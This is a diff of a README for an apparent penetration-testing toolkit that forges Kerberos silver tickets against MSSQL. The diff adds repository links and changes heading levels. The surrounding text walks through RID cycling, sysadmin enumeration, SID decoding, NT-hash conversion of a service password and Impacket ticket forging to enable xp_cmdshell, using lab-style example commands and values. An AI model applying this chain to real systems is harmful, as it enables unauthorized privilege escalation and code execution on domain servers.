@@ -2,20 +2,20 @@
 
 Short scripts that make easier the escalation of privileges inside MSSQL via forging silver tickets. Having MSSQL service account controlled an attacker can forge kerberos tickets including arbitrary identities within the target server and Active Directory domain. The goal is to include an object that is a sysadmin in the forged ticket to connect to the MSSQL service with its rights by passing the forged ticket to enable and use `xp_cmdshell` for RCE when function is available.
 
-Although its common to default to `Administrator` / `Administrators` / `Domain Admins` / `Enterprise Admins` for the injected objects, enumerating whether an object is a sysadmin its a way of ensuring this privileged rights. The default is to query `enum_logins` to show logins and identify any object with `sysadmin` flag set to `1`, but its common to not have the permission to enum all the logins (`VIEW ANY DEFINITION`), missing entries and only seeing defaults (`sa`, `BUILTIN\Users`). Manually querying for `IS_SRVROLEMEMBER` on each discovered object is a good alternative Ive found useful, and **[`BuildSysadminQuery.py`]() creates this long query from a user list and short domain name ready to paste and run**.
+Although its common to default to `Administrator` / `Administrators` / `Domain Admins` / `Enterprise Admins` for the injected objects, enumerating whether an object is a sysadmin its a way of ensuring this privileged rights. The default is to query `enum_logins` to show logins and identify any object with `sysadmin` flag set to `1`, but its common to not have the permission to enum all the logins (`VIEW ANY DEFINITION`), missing entries and only seeing defaults (`sa`, `BUILTIN\Users`). Manually querying for `IS_SRVROLEMEMBER` on each discovered object is a good alternative Ive found useful, and **[`BuildSysadminQuery.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/BuildSysadminQuery.py) creates this long query from a user list and short domain name ready to paste and run**.
 
-In order to forge MSSQL silver tickets need to include the domain SID, which can be discovered via MSSQL with `SUSER_SID` query on known user but output is a raw hex string. **[`DecodeSid.py`]() decodes this string to the human readable format (`S-1-5-21-...`)**.
+In order to forge MSSQL silver tickets need to include the domain SID, which can be discovered via MSSQL with `SUSER_SID` query on known user but output is a raw hex string. **[`DecodeSid.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/DecodeSid.py) decodes this string to the human readable format (`S-1-5-21-...`)**.
 
-To forge the ticket use Impacket's `ticketer.py`. **[`TicketGen.sh`]() is the `ticketer.py` command but filled with the essential flags and organized for easier usage**. 
+To forge the ticket use Impacket's `ticketer.py`. **[`TicketGen.sh`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/TicketGen.sh) is the `ticketer.py` command but filled with the essential flags and organized for easier usage**. 
 
 ### Scripts
 
-1. [`BuildSysadminQuery.py`]() - Create SQL query from user list to check sysadmins
-2. [`DecodeSid.py`]() - Decode raw hex SID obtained via `SUSER_SID`
-3. [`TicketGen.sh`]() - Generate silver ticket with Impacket's `ticketer.py`
+1. [`BuildSysadminQuery.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/BuildSysadminQuery.py) - Create SQL query from user list to check sysadmins
+2. [`DecodeSid.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/DecodeSid.py) - Decode raw hex SID obtained via `SUSER_SID`
+3. [`TicketGen.sh`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/TicketGen.sh) - Generate silver ticket with Impacket's `ticketer.py`
 
 ### Usage
-##### BuildSysadminQuery.py
+#### BuildSysadminQuery.py
 
 ```
 python3 BuildSysadminQuery.py <users.txt> -d <SHORTDN> --compact
@@ -48,7 +48,7 @@ options:
   --compact             emit on one line instead of one check per line
 ```
 
-##### DecodeSid.py
+#### DecodeSid.py
 
 (Needs `impacket`, if missing install with `pip install impacket`)
 
@@ -67,7 +67,7 @@ options:
                         Raw SID as a hex string (e.g. 0105000000000005...)
 ```
 
-##### TicketGen.sh
+#### TicketGen.sh
 
 Edit script
 
@@ -94,10 +94,10 @@ Ticket will be saved in current directory (`<username>.ccache`)
 
 1. Connect to MSSQL service (guest session)
 2. Enumerate objects with RID cycling, select objects to target
-3. Enumerate logins. Build query for targeted objects using [`BuildSysadminQuery.py`]() and run the query, identify sysadmin/s and match target username to RID (or, if no sysadmin found, default to administrator / DAs group, ...)
-4. Get raw domain user SID and decode with [`DecodeSid.py`](), strip RID
+3. Enumerate logins. Build query for targeted objects using [`BuildSysadminQuery.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/BuildSysadminQuery.py) and run the query, identify sysadmin/s and match target username to RID (or, if no sysadmin found, default to administrator / DAs group, ...)
+4. Get raw domain user SID and decode with [`DecodeSid.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/DecodeSid.py), strip RID
 5. Convert MSSQL service account password to NT hash if hold plaintext
-6. Generate ticket with [`TicketGen.py`]() including idetified sysadmin object/s, SPN, SID, NT hash, etc.
+6. Generate ticket with [`TicketGen.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/TicketGen.sh) including idetified sysadmin object/s, SPN, SID, NT hash, etc.
 
 ##### Example:
 
@@ -148,7 +148,7 @@ cat x.txt | cut -d'\' -f2 > users.txt
 
 Clean list to include only objects to target (admins, custom users and groups)
 
-Use [`BuildSysadminQuery.py`]() to build the query from the user list
+Use [`BuildSysadminQuery.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/BuildSysadminQuery.py) to build the query from the user list
 
 ```
 python3 BuildSysadminQuery.py -d NORTH users.txt --compact
@@ -176,7 +176,7 @@ select SUSER_SID('NORTH\administrator');
 
 `010500000000000515000000a7d9c776ac81da61b0aad2a6f4010000`
 
-Pass the string to [`DecodeSid.py`]()
+Pass the string to [`DecodeSid.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/DecodeSid.py)
 
 ```
 python3 DecodeSid.py -hex 010500000000000515000000a7d9c776ac81da61b0aad2a6f4010000
@@ -195,7 +195,7 @@ echo -n 'YouWillNotKerboroast1ngMeeeeee' | iconv -t utf-16le | openssl md4 -prov
 
 `sql_svc` NT Hash: `84a5092f53390ea48d660be52b93b804`
 
-Create silver ticket with impacket ticketer using [`TicketGen.py`]()
+Create silver ticket with impacket ticketer using [`TicketGen.py`](https://github.com/cac3r/mssql_silver_ticket_kit/blob/main/TicketGen.sh)
 - ☑ Invented SPN
 - ☑ Domain SID
 - ☑ Domain name
